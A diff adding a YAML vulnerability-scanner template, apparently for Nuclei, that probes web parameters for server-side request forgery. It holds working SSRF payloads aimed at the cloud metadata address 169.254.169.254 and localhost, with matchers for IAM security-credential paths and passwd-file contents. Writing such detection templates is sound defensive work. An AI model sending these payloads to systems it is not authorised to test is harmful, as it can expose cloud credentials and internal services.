@@ -1,0 +1,37 @@
+id: ssrf-internal-probe
+
+info:
+  name: SSRF — Internal Metadata and Localhost Probe
+  author: J0stif
+  severity: high
+  description: |
+    Probes common SSRF entry points with internal metadata URLs and
+    localhost addresses. Detects cloud metadata exposure and internal
+    service access via server-side request forgery.
+  tags: ssrf,injection,bug-bounty,cwes
+  reference:
+    - https://portswigger.net/web-security/ssrf
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/?url=http://169.254.169.254/latest/meta-data/"
+      - "{{BaseURL}}/?redirect=http://169.254.169.254/latest/meta-data/"
+      - "{{BaseURL}}/?src=http://127.0.0.1/"
+      - "{{BaseURL}}/?image=http://localhost/"
+      - "{{BaseURL}}/api/fetch?url=http://169.254.169.254/"
+      - "{{BaseURL}}/proxy?target=http://127.0.0.1:8080/"
+
+    matchers-condition: or
+    matchers:
+      - type: word
+        part: body
+        words:
+          - "ami-id"
+          - "instance-id"
+          - "local-ipv4"
+          - "iam/security-credentials"
+      - type: word
+        part: body
+        words:
+          - "root:x:0:0"
